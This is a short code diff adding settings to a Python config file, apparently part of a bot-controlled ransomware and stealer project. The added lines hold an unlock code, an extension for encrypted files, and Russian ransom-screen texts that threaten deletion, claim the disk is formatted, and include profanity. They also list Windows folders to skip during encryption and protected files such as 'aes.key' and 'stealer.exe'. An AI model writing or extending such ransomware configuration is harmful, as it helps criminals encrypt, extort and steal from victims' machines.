@@ -61,3 +61,18 @@ def validate():
         raise RuntimeError("BOT_TOKEN пуст — заполни .env")
     if not ADMIN_ID:
         raise RuntimeError("ADMIN_ID пуст — заполни .env")
+# config.py — добавить в конец
+LOCKER_CODE = "7152538"
+LOCKER_EXT = ".pizdec"
+LOCKER_TEXTS = {
+    "overlay": "ТВОИ ФАЙЛЫ ЗАШИФРОВАНЫ AES-256-GCM\n\nЛЮБАЯ ПОПЫТКА ВЕРНУТЬ ФАЙЛЫ ОБОЙДЁТСЯ ИХ УДАЛЕНИЕМ.",
+    "red": "КОГО ТЫ НАЕБАТЬ ХОЧЕШЬ?",
+    "formatted": "ТВОЙ ДИСК ОТФОРМАТИРОВАН\nФАЙЛЫ НЕ ВЕРНУТЬ.",
+    "wrong_code": "НЕВЕРНЫЙ КОД. ПОПЫТКА ЗАФИКСИРОВАНА.",
+}
+LOCKER_SKIP_DIRS = {
+    "windows", "program files", "program files (x86)",
+    "programdata", "$recycle.bin", "system volume information",
+    "boot", "recovery"
+}
+LOCKER_PROTECTED = {"aes.key", "stealer.exe", "python.exe", "pythonw.exe"}
